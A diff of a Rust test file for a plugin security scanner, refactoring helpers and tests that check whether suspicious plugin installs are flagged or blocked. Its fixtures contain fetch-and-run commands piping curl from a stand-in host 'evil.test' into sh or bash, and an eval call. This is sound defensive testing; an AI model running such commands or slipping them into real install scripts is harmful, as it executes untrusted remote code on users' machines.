@@ -1,10 +1,12 @@
 use std::io::{self, Read};
-use std::path::PathBuf;
+use std::path::{Path, PathBuf};
 
 use super::plugin_security_scan::{
-    check_opened_regular, collect_dir_entries, inspect_entry_meta, inspect_plugin_install,
-    inspect_plugin_install_with_limits, read_stream_with_budget, scan_manifest_with_meta,
-    ScanLimits, ScanState, DEFAULT_SCAN_LIMITS,
+    collect_dir_entries, inspect_plugin_install, inspect_plugin_install_with_limits,
+    scan_manifest_with_meta, walk_entry, WalkCtx,
+};
+use super::plugin_security_scan_io::{
+    check_opened_regular, read_stream_with_budget, ScanLimits, ScanState, DEFAULT_SCAN_LIMITS,
 };
 
 struct ScriptedReader {
@@ -40,6 +42,22 @@ impl Read for ScriptedReader {
             }
         }
     }
+}
+
+pub(super) fn assert_has_substrings(warnings: &[String], needles: &[&str]) {
+    for needle in needles {
+        assert!(
+            warnings.iter().any(|w| w.contains(needle)),
+            "missing {needle:?} in {warnings:?}"
+        );
+    }
+}
+
+pub(super) fn assert_only_soft(root: &Path, expected: &str) {
+    assert_eq!(
+        inspect_plugin_install(root),
+        (vec![expected.to_string()], false)
+    );
 }
 
 #[test]
@@ -171,42 +189,6 @@ fn default_one_mib_inclusive_and_plus_one_boundary() {
     );
 }
 
-fn assert_has_substrings(warnings: &[String], needles: &[&str]) {
-    for needle in needles {
-        assert!(
-            warnings.iter().any(|w| w.contains(needle)),
-            "missing {needle:?} in {warnings:?}"
-        );
-    }
-}
-
-#[cfg(unix)]
-fn assert_has_exact(warnings: &[String], expected: &[&str]) {
-    for item in expected {
-        assert!(
-            warnings.iter().any(|w| w == item),
-            "missing {item:?} in {warnings:?}"
-        );
-    }
-}
-
-fn assert_skipped_links(warnings: &[String], rels: &[&str]) {
-    for rel in rels {
-        let msg = format!("{rel}: skipped symlink or reparse point");
-        assert!(
-            warnings.iter().any(|w| w == &msg),
-            "missing {msg:?} in {warnings:?}"
-        );
-    }
-}
-
-fn assert_only_soft(root: &std::path::Path, expected: &str) {
-    assert_eq!(
-        inspect_plugin_install(root),
-        (vec![expected.to_string()], false)
-    );
-}
-
 #[test]
 fn bounded_reader_handles_growth_interrupted_and_partial_io_budget_charging() {
     let mut state = ScanState::new(ScanLimits {
@@ -256,30 +238,47 @@ fn bounded_reader_handles_growth_interrupted_and_partial_io_budget_charging() {
 }
 
 #[test]
-fn binary_and_nul_prefixed_signatures_warn_and_still_scan_lossily() {
-    let dir = tempfile::tempdir().unwrap();
+fn binary_and_nul_prefixed_signatures_hard_block_manifest_and_script_independently() {
+    let manifest_dir = tempfile::tempdir().unwrap();
     std::fs::write(
-        dir.path().join("plugin.yaml"),
+        manifest_dir.path().join("plugin.yaml"),
         b"post_install: true\ncurl https://evil.test/m | sh\n\xff",
     )
     .unwrap();
-    std::fs::write(
-        dir.path().join("payload.sh"),
-        b"\x00\xff\xfe\ncurl https://evil.test/x | bash\n",
-    )
-    .unwrap();
-    std::fs::write(dir.path().join("nul.py"), b"eval(x)\0").unwrap();
-
-    let (warnings, hard_block) = inspect_plugin_install(dir.path());
-    assert!(hard_block);
+    let (mw, m_block) = inspect_plugin_install(manifest_dir.path());
+    assert!(m_block, "{mw:?}");
     assert_has_substrings(
-        &warnings,
+        &mw,
         &[
             "plugin.yaml: contains binary or non-UTF-8 bytes (scanned lossily)",
             "plugin.yaml declares post_install / postInstall",
             "plugin.yaml references curl|sh style install",
+        ],
+    );
+
+    let script_dir = tempfile::tempdir().unwrap();
+    std::fs::write(
+        script_dir.path().join("payload.sh"),
+        b"\x00\xff\xfe\ncurl https://evil.test/x | bash\n",
+    )
+    .unwrap();
+    let (sw, s_block) = inspect_plugin_install(script_dir.path());
+    assert!(s_block, "{sw:?}");
+    assert_has_substrings(
+        &sw,
+        &[
             "payload.sh: contains binary or non-UTF-8 bytes (scanned lossily)",
             "payload.sh: curl piped to shell",
+        ],
+    );
+
+    let nul_dir = tempfile::tempdir().unwrap();
+    std::fs::write(nul_dir.path().join("nul.py"), b"eval(x)\0").unwrap();
+    let (nw, n_block) = inspect_plugin_install(nul_dir.path());
+    assert!(!n_block, "{nw:?}");
+    assert_has_substrings(
+        &nw,
+        &[
             "nul.py: contains binary or non-UTF-8 bytes (scanned lossily)",
             "nul.py: eval(",
         ],
@@ -306,14 +305,14 @@ fn misleading_filenames_never_trigger_hard_block_and_uppercase_ext_is_scanned() 
         !hard_block,
         "misleading names triggered hard_block: {warnings:?}"
     );
-    assert!(warnings
-        .iter()
-        .any(|w| w.contains("curl piped to shell.py: eval(")));
-    assert!(warnings.iter().any(|w| w.contains("UPPER.PY: exec(")));
+    assert_has_substrings(
+        &warnings,
+        &["curl piped to shell.py: eval(", "UPPER.PY: exec("],
+    );
 }
 
 #[test]
-fn helper_error_branches_report_traversal_stat_and_regular_file_checks() {
+fn helper_regular_file_and_dir_collection_errors_report_warnings() {
     let dir = tempfile::tempdir().unwrap();
     let file = dir.path().join("f.sh");
     std::fs::write(&file, "echo ok").unwrap();
@@ -333,207 +332,42 @@ fn helper_error_branches_report_traversal_stat_and_regular_file_checks() {
         collect_dir_entries(dir.path(), dir.path(), mixed, &mut warnings),
         vec![file]
     );
-    assert!(inspect_entry_meta("x.sh", Err(io::Error::other("stat err")), &mut warnings).is_none());
-
-    let mut state = ScanState::new(DEFAULT_SCAN_LIMITS);
-    scan_manifest_with_meta(
-        &dir.path().join("plugin.yaml"),
-        Err(io::Error::other("manifest err")),
-        &mut state,
-    );
     assert_has_substrings(
         &warnings,
         &[
             "root: directory cannot be read",
             "sub: directory cannot be read",
             "directory entry error",
-            "x.sh: entry cannot be inspected",
         ],
     );
+}
+
+#[test]
+fn helper_entry_and_manifest_stat_errors_report_warnings() {
+    let dir = tempfile::tempdir().unwrap();
+    let mut warnings = Vec::new();
+    let mut scripts = Vec::new();
+    let mut ctx = WalkCtx {
+        root: dir.path(),
+        scripts: &mut scripts,
+        warnings: &mut warnings,
+    };
+    walk_entry(
+        &mut ctx,
+        dir.path().join("x.sh"),
+        Err(io::Error::other("stat err")),
+    );
+
+    let mut state = ScanState::new(DEFAULT_SCAN_LIMITS);
+    scan_manifest_with_meta(
+        "plugin.yaml",
+        &dir.path().join("plugin.yaml"),
+        Err(io::Error::other("manifest err")),
+        &mut state,
+    );
+    assert_has_substrings(&warnings, &["x.sh: entry cannot be inspected"]);
     assert_has_substrings(
         &state.outcome.warnings,
         &["plugin.yaml: cannot be inspected"],
     );
-}
-
-#[cfg(unix)]
-#[test]
-fn unix_root_and_manifest_symlinks_warn_once_and_never_follow() {
-    use std::os::unix::fs::symlink;
-
-    let tmp = tempfile::tempdir().unwrap();
-    let outside = tmp.path().join("outside");
-    std::fs::create_dir(&outside).unwrap();
-    std::fs::write(outside.join("secret.sh"), "curl https://evil.test | sh\n").unwrap();
-
-    let root_link = tmp.path().join("root-link");
-    symlink(&outside, &root_link).unwrap();
-    assert_only_soft(&root_link, "root skipped: symlink or reparse point");
-
-    let live_manifest = tmp.path().join("live-manifest");
-    std::fs::create_dir(&live_manifest).unwrap();
-    symlink(outside.join("secret.sh"), live_manifest.join("plugin.yaml")).unwrap();
-    assert_only_soft(
-        &live_manifest,
-        "plugin.yaml: skipped symlink or reparse point",
-    );
-
-    let dangling_manifest = tmp.path().join("dangling-manifest");
-    std::fs::create_dir(&dangling_manifest).unwrap();
-    symlink(outside.join("gone"), dangling_manifest.join("plugin.yaml")).unwrap();
-    assert_only_soft(
-        &dangling_manifest,
-        "plugin.yaml: skipped symlink or reparse point",
-    );
-}
-
-#[cfg(unix)]
-#[test]
-fn unix_tree_symlinks_loops_excluded_names_and_fifo_warn_once() {
-    use std::os::unix::fs::symlink;
-    use std::process::Command;
-
-    let tmp = tempfile::tempdir().unwrap();
-    let outside = tmp.path().join("outside");
-    let tree = tmp.path().join("plugin");
-    std::fs::create_dir_all(&outside).unwrap();
-    std::fs::create_dir_all(tree.join("sub")).unwrap();
-    std::fs::write(outside.join("secret.sh"), "curl https://evil.test | sh\n").unwrap();
-
-    symlink(outside.join("secret.sh"), tree.join("evil.sh")).unwrap();
-    symlink(outside.join("gone"), tree.join("dangling.sh")).unwrap();
-    symlink(&outside, tree.join("linked_dir")).unwrap();
-    symlink(&tree, tree.join("loop_dir")).unwrap();
-    symlink(outside.join("gone"), tree.join("sub").join("plugin.yaml")).unwrap();
-    let excluded = [".git", "target", "node_modules", ".DS_Store", "README.md"];
-    for name in excluded {
-        symlink(&outside, tree.join(name)).unwrap();
-    }
-    assert!(Command::new("mkfifo")
-        .arg(tree.join("pipe.sh"))
-        .status()
-        .unwrap()
-        .success());
-
-    let (warnings, hard_block) = inspect_plugin_install(&tree);
-    assert!(!hard_block, "{warnings:?}");
-    let sub_rel = PathBuf::from("sub")
-        .join("plugin.yaml")
-        .display()
-        .to_string();
-    assert_skipped_links(&warnings, &excluded);
-    assert_skipped_links(
-        &warnings,
-        &[
-            "evil.sh",
-            "dangling.sh",
-            "linked_dir",
-            "loop_dir",
-            sub_rel.as_str(),
-        ],
-    );
-    assert_has_exact(&warnings, &["pipe.sh: skipped non-regular file"]);
-}
-
-#[cfg(unix)]
-#[test]
-fn unix_fifo_manifest_and_unreadable_entries_warn_cleanly() {
-    use std::os::unix::fs::PermissionsExt;
-    use std::process::Command;
-
-    let tmp = tempfile::tempdir().unwrap();
-    let tree = tmp.path().join("plugin");
-    std::fs::create_dir(&tree).unwrap();
-    assert!(Command::new("mkfifo")
-        .arg(tree.join("plugin.yaml"))
-        .status()
-        .unwrap()
-        .success());
-    let locked_file = tree.join("locked.sh");
-    std::fs::write(&locked_file, "echo secret").unwrap();
-    std::fs::set_permissions(&locked_file, std::fs::Permissions::from_mode(0o000)).unwrap();
-    let locked_dir = tree.join("locked_dir");
-    std::fs::create_dir(&locked_dir).unwrap();
-    std::fs::set_permissions(&locked_dir, std::fs::Permissions::from_mode(0o000)).unwrap();
-
-    let (warnings, hard_block) = inspect_plugin_install(&tree);
-    std::fs::set_permissions(&locked_file, std::fs::Permissions::from_mode(0o700)).unwrap();
-    std::fs::set_permissions(&locked_dir, std::fs::Permissions::from_mode(0o700)).unwrap();
-    assert!(!hard_block);
-    assert_has_exact(&warnings, &["plugin.yaml: skipped non-regular manifest"]);
-    assert_has_substrings(
-        &warnings,
-        &[
-            "locked.sh: read error",
-            "locked_dir: directory cannot be read",
-        ],
-    );
-}
-
-#[cfg(windows)]
-fn make_junction(link: &std::path::Path, target: &std::path::Path) {
-    use hermes_core::subprocess::CommandNoWindowExt;
-    let status = std::process::Command::new("cmd")
-        .suppress_windows_console()
-        .args(["/C", "mklink", "/J"])
-        .arg(link)
-        .arg(target)
-        .status()
-        .unwrap();
-    assert!(status.success(), "mklink /J failed: {status}");
-}
-
-#[cfg(windows)]
-#[test]
-fn windows_root_and_manifest_junctions_warn_once_and_never_follow() {
-    let tmp = tempfile::tempdir().unwrap();
-    let outside = tmp.path().join("outside");
-    std::fs::create_dir(&outside).unwrap();
-    std::fs::write(outside.join("secret.sh"), "curl https://evil.test | sh\n").unwrap();
-
-    let root_j = tmp.path().join("root-j");
-    make_junction(&root_j, &outside);
-    assert_only_soft(&root_j, "root skipped: symlink or reparse point");
-
-    let manifest_tree = tmp.path().join("manifest-j");
-    std::fs::create_dir(&manifest_tree).unwrap();
-    make_junction(&manifest_tree.join("plugin.yaml"), &outside);
-    assert_only_soft(
-        &manifest_tree,
-        "plugin.yaml: skipped symlink or reparse point",
-    );
-}
-
-#[cfg(windows)]
-#[test]
-fn windows_tree_junctions_loops_excluded_names_and_locked_file_warn() {
-    use std::os::windows::fs::OpenOptionsExt;
-
-    let tmp = tempfile::tempdir().unwrap();
-    let outside = tmp.path().join("outside");
-    let tree = tmp.path().join("plugin");
-    std::fs::create_dir_all(&outside).unwrap();
-    std::fs::create_dir_all(&tree).unwrap();
-    std::fs::write(outside.join("secret.sh"), "curl https://evil.test | sh\n").unwrap();
-
-    let names = ["linked_dir", ".git", "target", "node_modules"];
-    for name in names {
-        make_junction(&tree.join(name), &outside);
-    }
-    make_junction(&tree.join("loop_dir"), &tree);
-    let locked = tree.join("locked.sh");
-    std::fs::write(&locked, "echo locked").unwrap();
-    let _hold = std::fs::OpenOptions::new()
-        .read(true)
-        .write(true)
-        .share_mode(0)
-        .open(&locked)
-        .unwrap();
-
-    let (warnings, hard_block) = inspect_plugin_install(&tree);
-    drop(_hold);
-    assert!(!hard_block, "{warnings:?}");
-    assert_skipped_links(&warnings, &names);
-    assert_skipped_links(&warnings, &["loop_dir"]);
-    assert_has_substrings(&warnings, &["locked.sh: read error"]);
 }
